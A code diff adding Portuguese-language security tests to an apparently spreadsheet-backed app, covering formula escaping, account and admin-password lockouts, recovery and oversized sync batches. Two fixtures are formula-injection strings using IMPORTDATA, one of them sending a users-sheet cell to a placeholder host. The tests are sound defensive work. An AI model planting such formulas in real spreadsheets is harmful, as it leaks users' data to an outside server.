@@ -397,6 +397,67 @@ describe('auditoria e "Ver como…" (2B)', () => {
   });
 });
 
+describe('revisão de segurança', () => {
+  it('textos que a planilha leria como fórmula são gravados como texto e lidos de volta iguais', () => {
+    const perigosos = ['=IMPORTDATA("https://x/?"&Usuarios!H2)', '+1', '-cmd', '@SUM(A1)', '	=1'];
+    const gravadas = nucleo.linhasSeguras([[...perigosos, 'normal', '12,50', '']]);
+    for (const c of gravadas[0].slice(0, perigosos.length)) expect(c.startsWith("'")).toBe(true);
+    expect(gravadas[0].slice(perigosos.length)).toEqual(['normal', '12,50', '']);
+    // a planilha pode devolver com ou sem o apóstrofo: nos dois casos o valor volta igual
+    expect(nucleo.linhasLidas(gravadas)[0].slice(0, perigosos.length)).toEqual(perigosos);
+    expect(nucleo.linhasLidas([perigosos])[0]).toEqual(perigosos);
+    expect(nucleo.celulaLida("'texto com apóstrofo")).toBe("'texto com apóstrofo");
+  });
+
+  it('o login digitado como fórmula vira texto na auditoria', () => {
+    adminPronto();
+    acesso.entrar(ctx, '=IMPORTDATA("https://x")', 'qualquer');
+    const linha = nucleo.linhasSeguras(auditoria.filter((l) => l[2] === 'login_recusado'))[0];
+    expect(linha[1].startsWith("'=")).toBe(true);
+  });
+
+  it('trocar senha: 5 erros na senha atual bloqueiam a conta e encerram a sessão', () => {
+    const { token } = adminPronto();
+    const s = () => acesso.validarSessao(ctx, token, true);
+    for (let i = 0; i < 4; i++) expect(acesso.trocarSenha(ctx, s(), 'errada ' + i, 'outra senha boa').codigo).toBe(400);
+    expect(acesso.trocarSenha(ctx, s(), 'errada 5', 'outra senha boa').erro).toMatch(/bloqueada/);
+    expect(acesso.validarSessao(ctx, token, true).ok).toBe(false);
+    expect(acesso.entrar(ctx, 'chefe', 'girassol azul').erro).toMatch(/bloqueada/);
+  });
+
+  it('senha de administrador: tentar a atual pela troca também conta no limite de 3', () => {
+    const { token } = adminPronto();
+    const s = () => acesso.validarSessao(ctx, token, true);
+    acesso.definirSenhaAdmin(ctx, s(), '', 'errada 1', 'nova senha forte');
+    acesso.definirSenhaAdmin(ctx, s(), '', 'errada 2', 'nova senha forte');
+    expect(acesso.definirSenhaAdmin(ctx, s(), '', 'errada 3', 'nova senha forte').erro).toMatch(/bloqueado por 1 hora/);
+    expect(acesso.definirSenhaAdmin(ctx, s(), '', SENHA_ADMIN, 'nova senha forte').codigo).toBe(423);
+    acesso.sairModoAdmin(ctx, s());
+    expect(acesso.entrarModoAdmin(ctx, s(), SENHA_ADMIN).erro).toMatch(/bloqueado/);
+  });
+
+  it('a senha do dia a dia não pode virar igual à de administrador', () => {
+    const { token } = adminPronto();
+    expect(acesso.trocarSenha(ctx, acesso.validarSessao(ctx, token, true), 'girassol azul', SENHA_ADMIN).erro).toMatch(/diferente da senha de administrador/);
+  });
+
+  it('a recuperação pelo editor apaga também a senha de administrador', () => {
+    adminPronto();
+    const { senha } = acesso.prepararAdministrador(ctx, 'chefe', 'Chefe');
+    const l = acesso.entrar(ctx, 'chefe', senha);
+    acesso.trocarSenha(ctx, acesso.validarSessao(ctx, l.token, true), '', 'jardim novo 7');
+    const s = acesso.validarSessao(ctx, l.token, true);
+    expect(s.usuario.admin_hash).toBe('');
+    expect(acesso.entrarModoAdmin(ctx, s, SENHA_ADMIN).erro).toMatch(/Crie a senha/);
+  });
+
+  it('lote de sincronização grande demais é recusado', () => {
+    const tabelas = Object.fromEntries(Object.keys(nucleo.ESQUEMA).map((e) => [e, nucleo.tabelaEmMemoria()]));
+    const ops = Array.from({ length: 201 }, (_, i) => ({ id: 'o' + i, entidade: 'itens', registro_id: 'r' + i, operacao: 'criar', payload: { id: 'r' + i } }));
+    expect(nucleo.processar(tabelas, { acao: 'sincronizar', operacoes: ops }, 'T').codigo).toBe(400);
+  });
+});
+
 describe('permissões de gravação', () => {
   const ficha = (mudancas: object) => ({ ...fichaVazia('c1', 2026), criado_em: 'T1', atualizado_em: 'T1', ...mudancas });
   const op = (payload: object) => ({ id: 'op1', entidade: 'fichas', registro_id: 'c1', operacao: 'alterar', payload });
